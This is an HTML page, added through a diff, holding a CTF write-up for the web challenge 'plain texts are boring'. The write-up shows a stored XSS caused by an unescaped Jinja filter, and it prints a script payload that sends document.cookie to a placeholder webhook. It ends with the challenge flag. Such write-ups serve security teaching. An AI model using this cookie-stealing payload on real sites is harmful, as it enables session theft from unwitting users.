@@ -1,0 +1,93 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>plain texts are boring | Writeup · Gregorius Ramothy</title>
+<meta name="description" content="Web writeup from PETIR Quals 2026.">
+<meta name="theme-color" content="#14213d">
+<meta name="color-scheme" content="dark">
+<meta name="robots" content="noindex, nofollow">
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/css/style.css">
+<script>document.documentElement.classList.add("js");</script>
+<script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+
+<a class="skip-link" href="#content">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+
+<nav class="site-nav" aria-label="Primary">
+  <div class="wrap nav-inner">
+    <button class="menu-btn" id="menu-toggle" aria-label="Menu" aria-expanded="false" aria-controls="nav-links">
+      <span></span><span></span>
+    </button>
+    <div class="links" id="nav-links">
+      <a href="../index.html#experience">Experience</a>
+      <a href="../index.html#achievements">Achievements</a>
+      <a href="../index.html#writeups" aria-current="true">Writeups</a>
+      <a href="../index.html#skills">Skills</a>
+      <a href="../index.html#contact">Contact</a>
+    </div>
+  </div>
+</nav>
+
+<main id="content">
+<article class="wu-page wrap">
+  <p class="wu-back"><a href="../index.html#writeups">← All writeups</a></p>
+  <header class="wu-page-head">
+    <p class="label">PETIR Quals · 2026</p>
+    <h1>plain texts are boring</h1>
+    <div class="wu-meta">
+      <span class="wu-cat">Web</span><span class="wu-diff">baby</span>
+    </div>
+  </header>
+  <div class="wu-body">
+<p><em>Welcome to The Font Lab! We've just released a cool new tool to turn your boring text into aesthetic graffiti-like art.</em></p>
+<p><em>Disclaimer: This web app is currently in its Beta phase, and the rendering engine sometimes acts up if you give it unusual inputs. If you find a bug or spot anything weird, please report the URL using our Report to Admin feature. Our Admin is on standby and will review your submitted link immediately!</em></p>
+<p><strong>Attachment:</strong> <code>dist.zip</code> &amp; http://103.185.52.198:47126/
+<strong>Author:</strong> eve</p>
+<p><strong>Solution:</strong></p>
+<p><img src="assets/regen-78ec206e2f.webp" alt="Screenshot 1 from the plain texts are boring writeup" width="1200" height="570" loading="lazy" decoding="async"></p>
+<p>When I opened the site, a program converts text into graffiti. Then I checked the website's source code and found an XSS in <code>view.html</code>:</p>
+<pre><code class="language-html">{{ teks | safe }}
+</code></pre>
+<p><code>teks</code> comes straight from user input, but it is rendered with the <code>| safe</code> filter. So if I put a script in, the browser treats it as real HTML/JavaScript. That is a stored XSS.</p>
+<p>I asked ChatGPT to write the payload:</p>
+<pre><code class="language-html">&lt;script&gt;fetch('https://WEBHOOK/?c='+encodeURIComponent(document.cookie))&lt;/script&gt;
+</code></pre>
+<p>The flag is in <code>bot.js</code>:</p>
+<pre><code class="language-js">await page.setCookie({
+    name: 'kuki',
+    value: 'PETIR{fakeflag}',
+    domain: 'web',
+    httpOnly: false,
+    secure: false
+});
+</code></pre>
+<p>The bot sets the cookie <code>kuki</code>, and it sets <code>httpOnly: false</code>. That means JavaScript can read the cookie through <code>document.cookie</code>. So when the admin opens my XSS page, the payload just has to send the cookie to my webhook.</p>
+<p>The <code>/report</code> endpoint says the admin will review weird or broken spray. So I gave it the URL with the script parameter I already prepared:</p>
+<p><img src="assets/regen-d4895a7711.webp" alt="Screenshot 2 from the plain texts are boring writeup" width="1200" height="570" loading="lazy" decoding="async"></p>
+<p>After reporting, I checked the response that arrived at the webhook and got the flag:</p>
+<p><img src="assets/regen-f38b404cfc.webp" alt="Screenshot 3 from the plain texts are boring writeup" width="1200" height="570" loading="lazy" decoding="async"></p>
+<p><strong>Flag:</strong> <code>PETIR{tanknight_stop_forcing_me_to_make_challs}</code></p>
+  </div>
+  <nav class="wu-pager" aria-label="Writeups">
+    <a class="wu-pager-link wu-prev" href="petir-quals-2026-phantom.html"><span>← Previous</span>Phantom</a>
+    <a class="wu-pager-link wu-next" href="petir-quals-2026-pppnnnggg.html"><span>Next →</span>pppnnnggg</a>
+  </nav>
+  <p class="wu-source">Source: <a href="https://github.com/rem0vegg/writeups/blob/main/2026/REGEN2026/web/plain%20texts%20are%20boring%20-%20baby.md" target="_blank" rel="noopener noreferrer">view the markdown on GitHub ↗</a></p>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <span>© <span id="year">2026</span> Gregorius Ramothy Lumban Raja</span>
+    <span>Jakarta, Indonesia</span>
+    <a href="../index.html#top">Top ↑</a>
+  </div>
+</footer>
+
+</body>
+</html>
